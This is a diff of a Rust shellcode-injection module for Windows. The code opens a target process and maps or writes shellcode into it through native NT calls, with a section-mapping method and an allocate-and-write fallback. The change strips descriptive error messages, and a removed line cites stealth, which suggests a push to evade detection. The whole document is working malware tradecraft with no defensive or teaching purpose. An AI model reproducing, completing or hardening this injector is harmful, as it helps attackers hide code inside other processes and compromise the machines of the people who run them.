@@ -49,18 +49,18 @@ const SEC_COMMIT:          u32 = 0x0800_0000;
 // ViewUnmap — InheritDisposition for NtMapViewOfSection
 const VIEW_UNMAP: u32 = 2;
 
-pub fn inject(shellcode: &[u8]) -> Result<(), String> {
-    let target = find_inject_target().ok_or("no injectable target found")?;
+pub fn inject(shellcode: &[u8]) -> Result<(), ()> {
+    let target = find_inject_target().ok_or(())?;
     match target {
         TargetResult::Existing(pid) => inject_existing(pid, shellcode),
-        TargetResult::ToSpawn(_)    => Err("spawn fallback disabled for stealth".into()),
+        TargetResult::ToSpawn(_)    => Err(()),
     }
 }
 
 // ── Section-mapped injection (preferred) ────────────────────────────────────
 
-unsafe fn inject_section(proc: *mut c_void, shellcode: &[u8]) -> Result<(), String> {
-    let fn_close = dynload::close_handle().ok_or("CloseHandle")?;
+unsafe fn inject_section(proc: *mut c_void, shellcode: &[u8]) -> Result<(), ()> {
+    let fn_close = dynload::close_handle().ok_or(())?;
 
     // 1. Create a page-file-backed shared section large enough for the shellcode
     let mut section_handle: *mut c_void = null_mut();
@@ -75,7 +75,7 @@ unsafe fn inject_section(proc: *mut c_void, shellcode: &[u8]) -> Result<(), Stri
         null_mut(),
     );
     if status < 0 || section_handle.is_null() {
-        return Err(format!("NtCreateSection: {:#x}", status as u32));
+        return Err(());
     }
 
     // 2. Map into OUR process as RW so we can write the shellcode locally
@@ -97,7 +97,7 @@ unsafe fn inject_section(proc: *mut c_void, shellcode: &[u8]) -> Result<(), Stri
     );
     if status < 0 || local_base.is_null() {
         let _ = fn_close(section_handle);
-        return Err(format!("NtMapViewOfSection (local): {:#x}", status as u32));
+        return Err(());
     }
 
     // Write shellcode into the local RW view — this is a local memcpy, NOT cross-process
@@ -122,7 +122,7 @@ unsafe fn inject_section(proc: *mut c_void, shellcode: &[u8]) -> Result<(), Stri
     if status < 0 || remote_base.is_null() {
         let _ = nt_unmap_view_of_section(self_proc, local_base);
         let _ = fn_close(section_handle);
-        return Err(format!("NtMapViewOfSection (remote): {:#x}", status as u32));
+        return Err(());
     }
 
     // 4. Unmap our local view — we no longer need it
@@ -145,8 +145,8 @@ unsafe fn inject_section(proc: *mut c_void, shellcode: &[u8]) -> Result<(), Stri
 
 // ── Win32 fallback (NtAllocate + NtWrite — only if section mapping fails) ────
 
-unsafe fn inject_nt_fallback(proc: *mut c_void, shellcode: &[u8]) -> Result<(), String> {
-    let fn_close = dynload::close_handle().ok_or("CloseHandle")?;
+unsafe fn inject_nt_fallback(proc: *mut c_void, shellcode: &[u8]) -> Result<(), ()> {
+    let fn_close = dynload::close_handle().ok_or(())?;
 
     let mut base: *mut c_void = null_mut();
     let mut region_size = shellcode.len();
@@ -155,7 +155,7 @@ unsafe fn inject_nt_fallback(proc: *mut c_void, shellcode: &[u8]) -> Result<(), 
         MEM_COMMIT_RESERVE, PAGE_READWRITE,
     );
     if status < 0 || base.is_null() {
-        return Err(format!("NtAllocateVirtualMemory: {:#x}", status as u32));
+        return Err(());
     }
 
     let status = nt_write_virtual_memory(
@@ -163,7 +163,7 @@ unsafe fn inject_nt_fallback(proc: *mut c_void, shellcode: &[u8]) -> Result<(), 
         shellcode.as_ptr() as *const c_void, shellcode.len(), null_mut(),
     );
     if status < 0 {
-        return Err(format!("NtWriteVirtualMemory: {:#x}", status as u32));
+        return Err(());
     }
 
     let mut protect_base = base;
@@ -186,9 +186,9 @@ unsafe fn inject_nt_fallback(proc: *mut c_void, shellcode: &[u8]) -> Result<(), 
 
 // ── Dispatch ────────────────────────────────────────────────────────────────
 
-unsafe fn do_inject(proc: *mut c_void, shellcode: &[u8]) -> Result<(), String> {
+unsafe fn do_inject(proc: *mut c_void, shellcode: &[u8]) -> Result<(), ()> {
     if !init_syscalls() {
-        return Err("Failed to resolve NT syscalls".into());
+        return Err(());
     }
     // Prefer section mapping (no cross-process writes).
     // Fall back to NtWrite only if section mapping fails.
@@ -200,13 +200,13 @@ unsafe fn do_inject(proc: *mut c_void, shellcode: &[u8]) -> Result<(), String> {
 
 // ── Inject into an already-running process ──────────────────────────────────
 
-fn inject_existing(pid: u32, shellcode: &[u8]) -> Result<(), String> {
+fn inject_existing(pid: u32, shellcode: &[u8]) -> Result<(), ()> {
     unsafe {
-        let fn_open  = dynload::open_process().ok_or("OpenProcess")?;
-        let fn_close = dynload::close_handle().ok_or("CloseHandle")?;
+        let fn_open  = dynload::open_process().ok_or(())?;
+        let fn_close = dynload::close_handle().ok_or(())?;
 
         let handle = fn_open(INJECT_ACCESS, 0, pid);
-        if handle.is_null() { return Err("OpenProcess failed".into()); }
+        if handle.is_null() { return Err(()); }
 
         let result = do_inject(handle, shellcode);
         let _ = fn_close(handle);
